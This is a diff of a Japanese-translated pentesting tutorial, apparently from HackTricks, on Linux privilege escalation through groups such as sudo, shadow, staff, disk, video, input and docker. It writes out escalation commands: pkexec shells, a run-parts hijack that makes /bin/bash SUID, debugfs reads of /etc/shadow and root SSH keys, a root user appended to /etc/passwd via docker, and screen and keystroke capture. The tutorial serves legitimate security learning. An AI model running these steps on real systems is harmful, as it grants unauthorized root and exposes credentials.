@@ -1,12 +1,12 @@
-# Interesting Groups - Linux Privesc
+# <span class="translation-source-anchor" id="interesting-groups---linux-privesc"></span>興味深いグループ - Linux権限昇格
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Sudo/Adminグループ
+## <span class="translation-source-anchor" id="sudoadmin-groups"></span>sudo／管理者グループ
 
-### **PE - Method 1**
+### <span class="translation-source-anchor" id="pe---method-1"></span>**権限昇格 - 方法1**
 
-**場合によっては**、システムの **/etc/sudoers** ポリシー（またはそこからインクルードされるファイル）に、次のようなエントリが含まれています:<sup>[[3]](#references)</sup>
+**場合によっては**、システムの **/etc/sudoers**ポリシー（またはそこから読み込まれるファイル）に、次のようなエントリが含まれています。<sup>[[3]](#references)</sup>
 
 ```bash
 # Allow members of group sudo to execute any command
@@ -16,45 +16,45 @@
 %admin 	ALL=(ALL:ALL) ALL
 ```
 
-いずれかのエントリに一致するユーザーは、`sudo` を通じて任意の対象ユーザーとして任意のコマンドを実行できることを意味します（ポリシーのその他の条件に従います）。<sup>[[3]](#references)</sup>
+これは、いずれかのエントリに一致するユーザーが、`sudo`を使って任意のコマンドを任意の対象ユーザーとして実行できることを意味します（ポリシーのほかの条件に従います）。<sup>[[3]](#references)</sup>
 
-この場合、**root になるには、次を実行するだけです**:
+この場合、**rootになるには次を実行するだけです**：
 
 ```
 sudo su
 ```
 
-`sudo -l` でユーザー名のみを指定する制限付きの `adduser` の実行が許可されている場合、まだ存在しない同名のプライマリグループが作成されるか確認してください。そのグループに属する新規アカウントは、有効な sudoers ポリシーで `%group` に権限が付与されていれば、特権を得る可能性があります。これを権限昇格の経路と見なす前に、グループが作成されることと、そのグループに対するルールの両方を確認してください。アカウントの作成はシステムを変更するため、まずポリシーを確認してください。
+`sudo -l`で、ユーザー名のみを指定した`adduser`の制限付き実行が許可されている場合、まだ存在しない同名のプライマリグループが作成されるか確認してください。そのグループに属する新しいアカウントは、有効なsudoersポリシーですでに`%group`に権限が付与されていれば、権限を得る可能性があります。これを権限昇格経路とみなす前に、グループ作成の挙動とグループに対するルールの両方を確認してください。アカウントの作成はシステムに変更を加えるため、まずポリシーを確認してください。
 
-### PE - Method 2
+### <span class="translation-source-anchor" id="pe---method-2"></span>権限昇格 - 方法2
 
-すべての suid バイナリを探し、**Pkexec** バイナリがあるか確認してください:
+すべてのSUIDバイナリを見つけ、**Pkexec**があるか確認します：
 
 ```bash
 find / -perm -4000 2>/dev/null
 ```
 
-**pkexec が SUID binary**の場合、polkit が要求されたアクションを許可した場合に限り、別のユーザーとしてプログラムを実行できます。SUID bit があるだけで root になれるわけではありません。**sudo** または **admin** グループへの所属だけで十分だと決めつけず、インストールされている policy と対象セッションの authorization を確認してください。<sup>[[4]](#references)[[5]](#references)</sup>
+**pkexecがSUIDバイナリである場合**でも、polkitが要求されたアクションを許可した場合に限り、別のユーザーとしてプログラムを実行できます。SUIDビットがあるだけでroot権限が保証されるわけではありません。**sudo**や**admin**への所属だけで十分だと決めつけず、インストール済みのポリシーと対象セッションの認可を確認してください。<sup>[[4]](#references)[[5]](#references)</sup>
 
-別の [CVE-2021-4034](https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt) の経路では、まず `pkexec` が実行可能な **root-owned SUID** file であることを確認してください。その bit がないインストール済み binary は、advisory で説明されているローカル SUID escalation には該当しません。upstream の version string は手がかりにすぎません。ディストリビューションは[古い package version に fix を backport することがある](https://ubuntu.com/security/CVE-2021-4034)ため、脆弱と判断する前に、インストール済みの vendor package と mitigation を確認してください。
+別経路である[CVE-2021-4034](https://www.qualys.com/2022/01/25/cve-2021-4034/pwnkit.txt)については、まず`pkexec`が実行可能な**root所有のSUID**ファイルであることを確認してください。そのビットが設定されていないインストール済みバイナリは、勧告で説明されているローカルSUID権限昇格には該当しません。上流のバージョン文字列は手掛かりにすぎません。ディストリビューションは[古いパッケージバージョンに修正をバックポートする](https://ubuntu.com/security/CVE-2021-4034)場合があるため、脆弱だと判断する前に、インストール済みのベンダーパッケージと緩和策を確認してください。
 
-[CVE-2021-3560](https://securitylab.github.com/advisories/GHSL-2021-074-polkit/) は別の polkit の経路で、`pkexec` の SUID flaw ではなく、D-Bus authorization race です。インストール済みの vendor polkit package と、アクセス可能な特権 D-Bus action によって有用な変更が可能かを確認してください。アカウント作成の経路には AccountsService のような適切な service も必要です。また、新しいグループの sudo access は、実効的な sudo policy によって決まります。報告された polkit version や service がインストールされていることだけでは、候補にすぎません。特に vendor が[修正を backport している場合](https://access.redhat.com/security/cve/cve-2021-3560)は注意してください。Passive enumeration では race を発生させないでください。
+[CVE-2021-3560](https://securitylab.github.com/advisories/GHSL-2021-074-polkit/)は別のpolkit経路であり、`pkexec`のSUID脆弱性ではなく、D-Bus認可の競合状態です。インストール済みのベンダー提供polkitパッケージと、到達可能な特権付きD-Busアクションで有用な変更を実行できるかを確認してください。アカウント作成経路にはAccountsServiceのような適切なサービスも必要であり、新しいグループにsudoアクセスが付与されるかは有効なsudoポリシーによって決まります。報告されているpolkitのバージョンやサービスがインストールされているという事実だけでは、いずれも候補にすぎません。特にベンダーが[修正をバックポートしている](https://access.redhat.com/security/cve/cve-2021-3560)場合は注意してください。受動的な調査で競合状態を引き起こしてはなりません。
 
-古い Local Authority backend を引き続き使用しているディストリビューションでは、次のコマンドでグループルールを確認してください:
+古いLocal Authorityバックエンドをまだ使用しているディストリビューションでは、次のコマンドでグループルールを確認してください：
 
 ```bash
 cat /etc/polkit-1/localauthority.conf.d/*
 ```
 
-関連するグループ名とデフォルト設定はディストリビューションによって異なります。この用途でグループが役立つのは、ローカルポリシーでそのグループが指定されている場合のみです。<sup>[[5]](#references)</sup>
+該当するグループ名や既定値はディストリビューションによって異なります。ローカルポリシーで指定されているグループのみが、ここで役立ちます。<sup>[[5]](#references)</sup>
 
-**root になるには、次を実行できます**:
+**rootになるには次を実行できます**：
 
 ```bash
 pkexec "/bin/sh" #Authentication is required according to the local policy
 ```
 
-**pkexec** の実行を試みて、次の**エラー**が表示された場合:
+**pkexec**を実行しようとして、次の**エラー**が表示された場合：
 
 ```bash
 polkit-agent-helper-1: error response to PolicyKit daemon: GDBus.Error:org.freedesktop.PolicyKit1.Error.Failed: No session for cookie
@@ -62,9 +62,9 @@ polkit-agent-helper-1: error response to PolicyKit daemon: GDBus.Error:org.freed
 Error executing command as another user: Not authorized
 ```
 
-登録済みの authentication agent がない SSH セッションでは、ポリシー上は許可される操作でも、`pkexec` がこのエラーで失敗することがあります。polkit は、デスクトップ以外のセッション向けのテキスト認証 agent として `pkttyagent` を案内しています。正確な動作はバージョンやディストリビューションによって異なるため、ローカルのポリシーと agent の設定を確認してください。影響を受ける NixOS のバージョンで報告されている回避策の 1 つは、**2 つの異なる SSH セッション**を使用する方法です。<sup>[[1]](#references)[[4]](#references)[[5]](#references)</sup>
+認証エージェントが登録されていないSSHセッションでは、ポリシー上はアクションが許可される場合でも、`pkexec`がこのエラーで失敗することがあります。polkitでは、デスクトップ環境以外のセッション向けのテキスト認証エージェントとして`pkttyagent`が説明されています。正確な挙動はバージョンやディストリビューションによって異なるため、ローカルのポリシーとエージェントの設定を確認してください。影響を受ける一部のNixOSバージョンで報告されている回避策では、**2つの異なるSSHセッション**を使用します。<sup>[[1]](#references)[[4]](#references)[[5]](#references)</sup>
 
-あるアカウントの `su` へのアクセスを拒否する ACL が制御するのは、その実行ファイルであり、管理者権限で許可される操作へのあらゆる経路ではありません。管理者の認証情報が別途漏えいした場合は、`systemd-run` による一時的なシステムサービスの起動など、別の操作が実効 polkit ポリシーで許可されているか、認証 agent がどのユーザー ID を受け入れるか、起動されるサービスがどのユーザー ID で実行されるかを確認してください。[Polkit distinguishes authentication as the session owner from an administrator](https://polkit.pages.freedesktop.org/polkit/polkit.8.html)。また、[systemd-run can request a transient service from the system manager](https://systemd.io/CONTROL_GROUP_INTERFACE/)。履歴エントリ、インストール済みコマンド、または読み取り可能なポリシーファイルだけでは、認可や認証情報の有効性は確認できません。受動的な確認では、認証情報を入力したりユニットを起動したりしないでください。
+あるアカウントによる`su`へのアクセスを拒否するACLが制御するのはその実行ファイルであり、管理者権限で許可された操作に至るあらゆる経路ではありません。管理者の認証情報が別途漏えいしている場合は、有効なpolkitポリシーで、`systemd-run`を使った一時的なシステムサービスの起動など、別の操作が許可されているかを確認し、認証エージェントがどのIDを受け入れるか、起動されたサービスがどのIDで実行されるかを確認してください。[Polkitは、セッション所有者としての認証と管理者としての認証を区別します](https://polkit.pages.freedesktop.org/polkit/polkit.8.html)。また、一方、[systemd-run はシステムマネージャーに一時的なサービスを要求できます](https://systemd.io/CONTROL_GROUP_INTERFACE/) 履歴エントリ、インストール済みコマンド、または読み取り可能なポリシーファイルだけでは、認可や認証情報の有効性は確認できません。受動的な調査では、認証情報を送信したりユニットを起動したりしないでください。
 
 ```bash:session1
 echo $$ #Step1: Get current PID
@@ -77,43 +77,43 @@ pkttyagent --process <PID of session1> #Step 2, attach pkttyagent to session1
 #Step 4, you will be asked in this session to authenticate to pkexec
 ```
 
-## Wheel グループ
+## <span class="translation-source-anchor" id="wheel-group"></span>Wheelグループ
 
-sudoers ポリシーに次のエントリが含まれている場合もあります。
+sudoersポリシーに次のエントリが含まれている場合もあります。
 
 ```
 %wheel	ALL=(ALL:ALL) ALL
 ```
 
-これは、このエントリに一致するユーザーは、`sudo`を通じて任意の対象ユーザーとして任意のコマンドを実行できることを意味します（ポリシーの残りの条件に従います）。<sup>[[3]](#references)</sup>
+これは、このエントリに該当するユーザーが、ポリシーの他の条件に従い、`sudo`を使って任意の対象ユーザーとして任意のコマンドを実行できることを意味します。<sup>[[3]](#references)</sup>
 
-この場合、**rootになるには次を実行するだけです**：
+この場合、**rootになるには次を実行するだけです**。
 
 ```
 sudo su
 ```
 
-## Shadow グループ
+## <span class="translation-source-anchor" id="shadow-group"></span>Shadowグループ
 
-権限が許可されているシステムでは、**shadow** グループのユーザーは **/etc/shadow** を**読み取り**できます。対象システムの実際のモードと ACL を確認してください:<sup>[[6]](#references)[[7]](#references)</sup>
+権限設定で許可されているシステムでは、**shadow**グループのユーザーは **/etc/shadow**を**読み取る**ことができます。対象システムの実際のモードとACLを確認してください。<sup>[[6]](#references)[[7]](#references)</sup>
 
 ```
 -rw-r----- 1 root shadow 1824 Apr 26 19:10 /etc/shadow
 ```
 
-それでは、ファイルを読み、**いくつかのハッシュをクラックしてみましょう**。
+そのため、ファイルを読み取り、**ハッシュの一部をクラック**してみてください。
 
-ハッシュをトリアージする際のロック状態に関する補足:
-- `!` または `*` が付いたエントリは、通常、パスワードでの非対話型ログインには使用できません。
-- `!hash` はパスワードがロックされていたことを示します。残りの文字列は、ロックされる前のパスワードフィールドの内容です。
-- `*` を含むフィールドは有効な `crypt(3)` ハッシュではなく、UNIX パスワードでのログインを防ぎます。これを根拠に、以前パスワードが設定されていたかどうかを推測しないでください。
-直接ログインがブロックされている場合でも、アカウントの分類に役立ちます。<sup>[[6]](#references)</sup>
+ハッシュを調査する際の、ロック状態に関する簡単な補足です。
+- `!`または`*`を含むエントリでは、通常、パスワードによる対話型ログインはできません。
+- `!hash`は、パスワードがロックされていることを意味します。残りの文字列は、ロック前のパスワード欄の内容を表します。
+- `*`を含むフィールドは有効な`crypt(3)`ハッシュではなく、UNIXパスワードによるログインを防ぎます。これだけから、以前にパスワードが設定されていたかどうかを推測しないでください。
+直接ログインできない場合でも、アカウントの分類には役立ちます。<sup>[[6]](#references)</sup>
 
-## staff グループ
+## <span class="translation-source-anchor" id="staff-group"></span>Staffグループ
 
-**staff**: root 権限なしで、ユーザーがシステム（`/usr/local`）にローカルな変更を加えられるようにします（`/usr/local/bin` 内の実行ファイルはすべてのユーザーの PATH 変数に含まれており、同名の `/bin` および `/usr/bin` 内の実行ファイルを「上書き」できる点に注意してください）。監視やセキュリティにより関連する「adm」グループと比較してください。<sup>[[2]](#references)[[7]](#references)</sup>
+**staff**：root権限なしで、ユーザーがシステムにローカルな変更（`/usr/local`）を加えられるようにします（`/usr/local/bin`内の実行ファイルはすべてのユーザーのPATH変数に含まれ、同名の`/bin`や`/usr/bin`内の実行ファイルを「上書き」できる点に注意してください）。監視やセキュリティとの関連がより強い「adm」グループと比較してください。<sup>[[2]](#references)[[7]](#references)</sup>
 
-以下の例のように、`/usr/local/bin` が `PATH` 内で `/usr/bin` より先にある Debian の構成では、修飾なしのコマンドは最初に `/usr/local/bin` 内のものとして解決されます。対象システムで有効な `PATH` を確認してください。
+以下の例のように、Debianの設定で`PATH`内の`/usr/local/bin`が`/usr/bin`より前にある場合、パスを指定しないコマンドは最初に`/usr/local/bin`内のものとして解決されます。対象システムで実際に有効な`PATH`を確認してください。
 
 ```bash
 $ echo $PATH
@@ -123,9 +123,9 @@ $ echo $PATH
 /usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin
 ```
 
-特権プロセスが書き込み可能な `/usr/local/bin` を通じてパス指定のないコマンドを解決する場合、そのコマンドを置き換えることでプロセスの権限で実行させられる可能性があります。テストする前に、実際のパスと実行のトリガーを確認してください。
+特権プロセスが、書き込み可能な`/usr/local/bin`を通じてパスを指定しないコマンドを解決する場合、そのコマンドを置き換えると、プロセスの権限で実行される可能性があります。テストの前に、実際のパスと実行の契機を確認してください。
 
-Ubuntu システムでは、ログイン時に `pam_motd` が root として `run-parts --lsbsysinit` を使い、実行可能なスクリプトを実行します。cron ジョブでも `run-parts` が使われることがありますが、これはディストリビューションや設定によって異なります。<sup>[[10]](#references)[[11]](#references)</sup>
+Ubuntuシステムでは、ログイン時に`pam_motd`がroot権限で`run-parts --lsbsysinit`を介して実行可能なスクリプトを実行します。cronジョブでも`run-parts`が使われる場合がありますが、これはディストリビューションや設定によって異なります。<sup>[[10]](#references)[[11]](#references)</sup>
 
 ```bash
 $ cat /etc/crontab | grep run-parts
@@ -135,7 +135,7 @@ $ cat /etc/crontab | grep run-parts
 52 6    1 * *   root    test -x /usr/sbin/anacron || { cd / && run-parts --report /etc/cron.monthly; }
 ```
 
-新しいSSHログイン時に、`pspy`を使うと、このパスがターゲット上で実際に呼び出されているか確認できます。root権限がなくても、プロセスのコマンドラインを監視できます。<sup>[[10]](#references)[[12]](#references)</sup>
+新しいSSHログイン時に、`pspy`を使うと、このパスが対象上で実際に呼び出されているか確認できます。root権限なしでプロセスのコマンドラインを監視できます。<sup>[[10]](#references)[[12]](#references)</sup>
 
 ```bash
 $ pspy64
@@ -150,7 +150,7 @@ $ pspy64
 2024/02/01 22:02:15 CMD: UID=0     PID=17891  | -bash
 ```
 
-**Exploit**
+**悪用**
 
 ```bash
 # 0x1 Add a run-parts script in /usr/local/bin/
@@ -171,11 +171,11 @@ $ ls -la /bin/bash
 $ /bin/bash -p
 ```
 
-## ディスクグループ
+## <span class="translation-source-anchor" id="disk-group"></span>Diskグループ
 
-**disk** グループに所属すると、ブロックデバイスへの raw access が許可される場合があり、**root access に近い権限**を得られることがよくあります。Debian では root とほぼ同等と説明されていますが、対象のデバイス権限とストレージ構成を実際に確認してください。<sup>[[7]](#references)</sup>
+**disk**グループへの所属は、ブロックデバイスへの生のアクセスを許可する場合があり、多くの場合**root権限に近い状態**です。Debianではほぼrootと同等と説明されていますが、対象上の実際のデバイス権限とストレージ構成を確認してください。<sup>[[7]](#references)</sup>
 
-一般的なデバイスパスには `/dev/sd*` がありますが、NVMe やその他のストレージ構成では異なる名前が使われます。
+一般的なデバイスパスには`/dev/sd*`などがありますが、NVMeやその他のストレージ構成では異なる名前が使われます。
 
 ```bash
 df -h #Find where "/" is mounted
@@ -186,23 +186,23 @@ debugfs: cat /root/.ssh/id_rsa
 debugfs: cat /etc/shadow
 ```
 
-`debugfs` は ext2/ext3/ext4 ファイルシステム上で動作します。上記の `/root` や `/etc/shadow` などのパスは、開いたファイルシステム内のファイルを指し、`dump` の第2引数はネイティブファイルシステム上の出力先パスです。<sup>[[8]](#references)</sup> たとえば、開いたファイルシステムから `/tmp/asd1.txt` をネイティブファイルシステム上の `/tmp/asd2.txt` に抽出します。
+`debugfs`はext2/ext3/ext4ファイルシステムで動作します。上記の`/root`や`/etc/shadow`などのパスは、開いたファイルシステム内のファイルを指します。一方、`dump`の第2引数は、ネイティブファイルシステム上の出力先パスです。<sup>[[8]](#references)</sup>例として、開いたファイルシステムから`/tmp/asd1.txt`を抽出し、ネイティブファイルシステム上の`/tmp/asd2.txt`に保存します：
 
 ```bash
 debugfs /dev/sda1
 debugfs:  dump /tmp/asd1.txt /tmp/asd2.txt
 ```
 
-`-w` オプションはファイルシステムを読み書き可能な状態で開き、`write` コマンドはネイティブファイルを開いたファイルシステムにコピーします。マウント中の稼働中ファイルシステムでは、直接編集するとファイルシステムが破損するおそれがあるため、使用を避けてください。可能であればオフラインイメージを使って作業してください。<sup>[[8]](#references)</sup>
+`-w`オプションを指定するとファイルシステムを読み書き可能な状態で開き、`write`コマンドでネイティブファイルを開いたファイルシステムにコピーします。マウント中の稼働ファイルシステムでは、直接編集すると破損するおそれがあるため使用しないでください。可能であればオフラインイメージ上で作業してください。<sup>[[8]](#references)</sup>
 
 ```bash
 debugfs -w /dev/sda1
 debugfs:  write /tmp/asd1.txt /tmp/asd2.txt
 ```
 
-## Video グループ
+## <span class="translation-source-anchor" id="video-group"></span>Videoグループ
 
-コマンド `w` を使うと、システムに**誰がログインしているか**を確認でき、次のような出力が表示されます。<sup>[[20]](#references)</sup>
+`w`コマンドを使うと、**システムに誰がログインしているか**を確認でき、次のような出力が表示されます。<sup>[[20]](#references)</sup>
 
 ```bash
 USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT
@@ -210,28 +210,28 @@ yossi    tty1                      22:16    5:13m  0.05s  0.04s -bash
 moshe    pts/1    10.10.14.44      02:53   24:07   0.06s  0.06s /bin/bash
 ```
 
-**tty1** エントリは、Linux の最初の仮想コンソールを示します。ただし、それだけでユーザーが物理的にマシンの前にいることを証明するものではありません。特にコンテナやその他の環境では注意が必要です。<sup>[[21]](#references)</sup>
+**tty1**のエントリは最初のLinux仮想コンソールを示しますが、それだけでユーザーが物理的にマシンの前にいるとは限りません。特にコンテナなどの環境では注意が必要です。<sup>[[21]](#references)</sup>
 
-読み取り可能な framebuffer デバイスを公開しているシステムでは、**video** グループへの所属によって、そのデバイスへのアクセスが許可される場合があります。Linux framebuffer インターフェースのドキュメントでは、`/dev/fb0` は画面スナップショット用にコピーできる読み取り可能なメモリデバイスとして説明されています。`/sys/class/graphics/fb0/virtual_size` パスは、その fbdev sysfs 属性が存在する場合にのみ利用できるため、まず対象環境を確認してください。<sup>[[7]](#references)[[9]](#references)</sup>
+読み取り可能なフレームバッファデバイスを公開しているシステムでは、**video**グループへの所属によって、そのデバイスへのアクセスが許可される場合があります。Linuxのフレームバッファインターフェースの説明によると、`/dev/fb0`は読み取り可能なメモリデバイスで、画面のスナップショットを得るためにコピーできます。`/sys/class/graphics/fb0/virtual_size`パスは、fbdevの該当するsysfs属性が存在する場合にのみ利用できます。そのため、まず対象を確認してください。<sup>[[7]](#references)[[9]](#references)</sup>
 
 ```bash
 cat /dev/fb0 > /tmp/screen.raw
 cat /sys/class/graphics/fb0/virtual_size
 ```
 
-インストールされている **GIMP** バージョンに raw-data importer がある場合は、それを使って **`screen.raw`** を開きます。対応状況や操作項目は、バージョンやプラグインによって異なります。<sup>[[22]](#references)</sup>
+インストール済みの**GIMP**がrawデータのインポーターを提供している場合は、**`screen.raw`** をそのインポーターで開きます。対応状況や設定項目はバージョンやプラグインによって異なります。<sup>[[22]](#references)</sup>
 
-![ディスクグループ - ビデオグループ: raw画像を開くには、GIMPを使い、screen.rawファイルを選択して、ファイルの種類としてRaw image dataを選択します](<../../../images/image (463).png>)
+![Diskグループ - Videoグループ：Rawイメージを開くにはGIMPを使い、screen.rawファイルを選択して、ファイル形式としてRaw画像データを選択します](<../../../images/image (463).png>)
 
-画像の幅と高さをフレームバッファのジオメトリに合わせて設定し、出力が判読できるようになるまで、利用可能なピクセル形式/Image Typesを試します。<sup>[[9]](#references)</sup>
+画像の幅と高さをフレームバッファの形状に合わせて設定します。出力が判読できるようになるまで、利用可能なピクセル形式／画像タイプを試してください。<sup>[[9]](#references)</sup>
 
-![ディスクグループ - ビデオグループ: 次に、幅と高さを画面で使われている値に変更し、さまざまなImage Typesを試します（画面が最も見やすく表示されるものを選択します）](<../../../images/image (317).png>)
+![Diskグループ - Videoグループ：続いて幅と高さを画面で使用されている値に変更し、さまざまな画像タイプを試して、画面が最もよく表示されるものを選択します](<../../../images/image (317).png>)
 
-## Inputグループ
+## <span class="translation-source-anchor" id="input-group"></span>Inputグループ
 
-`input` グループにキーボードイベントデバイスへの読み取りアクセスを許可するシステムでは、グループメンバーはそのデバイスから生のキーストロークを監視できます。まず、実際のモードとACLを確認してください。アクティブなローカルシートでは、代わりに `uaccess` ACLを通じてアクセス権が付与されることがあり、グループ名だけではアクセスできるとは限りません。<sup>[[23]](#references)[[24]](#references)</sup>
+`input`グループにキーボードイベントデバイスへの読み取りアクセスを許可しているシステムでは、メンバーはそのデバイスから生のキー入力を監視できる場合があります。まず実際のモードとACLを確認してください。アクティブなローカルセッションには、代わりに`uaccess` ACLを通じてアクセス権が付与される場合があり、グループ名だけではアクセスが保証されません。<sup>[[23]](#references)[[24]](#references)</sup>
 
-キーボードの `eventX` ハンドラーを見つけ、現在のアカウントにそのノードの読み取り権限があることを確認してから、`evtest` で許可を得た短時間のテストを監視します。`--grab` は使用しないでください。排他的なアクセスを取得し、他のアプリケーションが入力を受け取れなくなることがあります。<sup>[[25]](#references)[[26]](#references)</sup>
+キーボードの`eventX`ハンドラーを見つけ、現在のアカウントがそのノードを読み取れることを確認してから、許可された短時間のテストを`evtest`で監視します。**使用しない**でください。`--grab`は排他的なアクセスを取得し、他のアプリケーションが入力を受け取れなくなることがあります。<sup>[[25]](#references)[[26]](#references)</sup>
 
 ```bash
 id -nG
@@ -241,25 +241,25 @@ getfacl /dev/input/eventX             # Check effective group/seat ACL access
 evtest /dev/input/eventX              # Stop with Ctrl-C after the test
 ```
 
-`EV_KEY` は入力済みテキストではなくキーコードを報告します。値 `1` は押下、`0` は解放、`2` はリピートを表します。これにより、その物理キーボードを使う別のセッションで入力されたキー（認証情報を含む）が漏れる可能性がありますが、それ自体で root access が得られるわけではありません。デスクトップコンポジターを使っても、raw device node へのアクセスは取り消されません。<sup>[[25]](#references)</sup>
+`EV_KEY`が報告するのは確定したテキストではなくキーコードです。値`1`は押下、`0`は解放、`2`はリピートを表します。これにより、別のセッションでその物理キーボードから入力されたキー（認証情報を含む）が漏れるおそれがありますが、それ自体がroot権限を与えるわけではありません。デスクトップコンポジターを使用しても、rawデバイスノードへのアクセスは取り消されません。<sup>[[25]](#references)</sup>
 
-より広範な ID とセッションの確認については、[users and sessions](../user-and-session-triage.md) を参照してください。
+より広範なIDとセッションの確認については、[ユーザーとセッション](../user-and-session-triage.md)を参照してください。
 
-## Root グループ
+## <span class="translation-source-anchor" id="root-group"></span>rootグループ
 
-**root** グループに所属しても root の UID が得られるわけではありませんが、root が所有するグループ書き込み可能なファイルは、特権サービスやライブラリがそれを使用する場合、調査する価値があります。これを privilege-escalation path と見なす前に、ファイルの実際の権限と用途を確認してください。
+**root**グループに所属していてもrootのUIDが付与されるわけではありませんが、`root`所有のグループ書き込み可能なファイルは、特権サービスやライブラリが読み込む場合、依然として注意が必要です。特権昇格経路とみなす前に、ファイルの実際の権限と用途を確認してください。
 
-**root グループのメンバーが変更できるファイルを確認する**:
+**rootメンバーが変更できるファイルを確認する**:
 
 ```bash
 find / -group root -perm -g=w 2>/dev/null
 ```
 
-## Docker Group
+## <span class="translation-source-anchor" id="docker-group"></span>Dockerグループ
 
-`docker` グループに所属すると、標準的な rootful インストールでは Docker daemon に対する root レベルのアクセス権が付与されます。bind mount はデフォルトで読み書き可能なため、この daemon を制御できるユーザーは、ホストの `/` をコンテナにマウントしてホスト上のファイルを変更できます。これにより、実質的にホスト上の root 権限を取得できます。<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+標準的なrootfulインストールでは、`docker`グループに所属すると、Dockerデーモンへのrootレベルのアクセス権が付与されます。バインドマウントはデフォルトで読み書き可能なため、デーモンを制御できるユーザーはホストの`/`をコンテナにマウントしてホスト上のファイルを変更できます。これにより、実質的にホスト上でroot権限を得られます。<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
-グループの所属情報は、`/etc/group`、`/etc/gshadow`、現在のプロセストークン間で一致していない場合があります。`id -nG` にユーザーが表示されないのに `newgrp docker` が成功する場合は、新しいシェルで `id` が示すグループを確認し、Docker socket に実際に書き込み可能か、rootful daemon が稼働しているかをテストしてください。グループ名だけでは、ホストを制御できるとは限りません。自動化された `newgrp` のプローブには制限時間を設け、パスワードプロンプトによって列挙が停止しないようにしてください。
+グループメンバーシップは、`/etc/group`、`/etc/gshadow`、および現在のプロセストークンの間で一致しないことがあります。`id -nG`にユーザーが表示されない一方で`newgrp docker`が成功する場合は、新しいシェルで`id`が示すグループを確認し、Dockerソケットに実際に書き込み可能か、またrootfulデーモンが稼働しているかを検証してください。グループ名だけではホストを制御できるとは限りません。自動化された`newgrp`の確認には制限時間を設け、パスワードプロンプトで列挙が停止しないようにしてください。
 
 ```bash
 docker image #Get images from the docker service
@@ -273,13 +273,13 @@ echo 'toor:$1$.ZcF5ts0$i4k6rQYzeegUkacRCvfxC0:0:0:root:/root:/bin/sh' >> /etc/pa
 docker run --rm -it --pid=host --net=host --privileged -v /:/mnt <imagename> chroot /mnt bash
 ```
 
-最後に、上記の提案が気に入らない場合や、何らかの理由（docker api firewall？）でうまくいかない場合は、こちらで説明されているように、**privileged containerを実行してそこからescapeする**方法もあります。
+最後に、前述の提案が気に入らない場合や、何らかの理由（Docker APIのファイアウォールなど）でうまくいかない場合は、ここで説明されているように、**特権コンテナを実行してそこから脱出する**方法もあります:
 
 {{#ref}}
 ../../containers-namespaces/container-security/
 {{#endref}}
 
-docker socketへの書き込み権限がある場合は、[**docker socketを悪用して権限昇格する方法についてのこの記事**](../../linux-basics/linux-privilege-escalation/index.html#writable-docker-socket)**を読んでください。**
+Dockerソケットへの書き込み権限がある場合は、Dockerソケットを悪用して特権を昇格する方法について[**こちらの記事**](../../linux-basics/linux-privilege-escalation/index.html#writable-docker-socket)をお読みください。
 
 {{#ref}}
 https://github.com/KrustyHack/docker-privilege-escalation
@@ -289,61 +289,61 @@ https://github.com/KrustyHack/docker-privilege-escalation
 https://fosterelli.co/privilege-escalation-via-docker.html
 {{#endref}}
 
-## lxc/lxd グループ
+## <span class="translation-source-anchor" id="lxclxd-group"></span>lxc/lxdグループ
 
 {{#ref}}
 lxd-privilege-escalation.md
 {{#endref}}
 
-## Adm グループ
+## <span class="translation-source-anchor" id="adm-group"></span>admグループ
 
-通常、**`adm`** グループの**メンバー**には、_/var/log/_ 内のログファイルを**読み取る**権限があります。\
-そのため、このグループに属するユーザーを侵害した場合は、必ず**ログを確認**してください。<sup>[[7]](#references)</sup>
+通常、**`adm`** グループの**メンバー**には、_/var/log/_ 内にあるログファイルを**読み取る**権限があります。\
+したがって、このグループに属するユーザーを侵害した場合は、必ず**ログを確認**してください。<sup>[[7]](#references)</sup>
 
-## Backup / Operator / lp / Mail グループ
+## <span class="translation-source-anchor" id="backup--operator--lp--mail-groups"></span>backup / operator / lp / mailグループ
 
-これらのグループの意味は、サービスやディストリビューションによって異なります。Debianでは、`backup` は委任されたバックアップ／復元、`lp` はプリンターデーモン、`mail` は `/var/mail` に関連付けられているため、グループへの所属を権限昇格の経路と判断する前に、ローカルの権限を確認してください。<sup>[[7]](#references)</sup>
+これらのグループの意味は、サービスやディストリビューションによって異なります。Debianでは、`backup`は委任されたバックアップ／復元、`lp`はプリンターデーモン、`mail`は`/var/mail`に関連付けられています。メンバーシップを特権昇格経路とみなす前に、ローカルの権限を確認してください。<sup>[[7]](#references)</sup>
 
-これらは直接root権限を得る経路というより、**認証情報の発見**につながることがよくあります。
-- **backup**: 設定ファイル、鍵、DB dump、tokenを含むアーカイブが見つかる可能性があります。
-- **operator**: プラットフォーム固有の運用アクセスにより、機密性の高い実行時データがleakする可能性があります。
-- **lp**: 印刷キューやスプールに、文書の内容が含まれている可能性があります。
-- **mail**: メールスプールから、パスワードリセット用リンク、OTP、内部認証情報が見つかる可能性があります。
+これらは直接root権限を得る経路というより、**認証情報を発見する**手掛かりになることがよくあります:
+- **backup**: 設定ファイル、鍵、データベースダンプ、トークンを含むアーカイブが見つかる可能性があります。
+- **operator**: プラットフォーム固有の運用アクセスにより、機密性の高い実行時データが漏えいする可能性があります。
+- **lp**: 印刷キューやスプールに文書の内容が含まれている場合があります。
+- **mail**: メールスプールから、パスワードリセットリンク、ワンタイムパスワード、内部認証情報が漏れる可能性があります。
 
-このようなグループへの所属は、価値の高いデータ露出の指摘事項として扱い、パスワードやtokenの使い回しを手掛かりに調査を進めてください。
+ここでのグループ所属は、価値の高いデータ露出の発見事項として扱い、パスワードやトークンの使い回しを調査してください。
 
-## Auth グループ
+## <span class="translation-source-anchor" id="auth-group"></span>auth グループ
 
-OpenBSDでS/Keyが設定されている場合、`/etc/skey` の所有者は `root:auth` であり、その記録へのアクセスには `auth` グループが必要です。YubiKeyの記録は `/var/db/yubikey` に保存されます。<sup>[[16]](#references)[[17]](#references)</sup> S/KeyまたはYubiKeyが有効な脆弱なOpenBSD 6.6の設定では、`auth` 権限を持つローカルユーザーがrootになれる場合がありました。Qualysは前提条件とexploitの手順を説明しており、リンク先のPoCはその手順を実装しています。<sup>[[18]](#references)[[19]](#references)</sup>
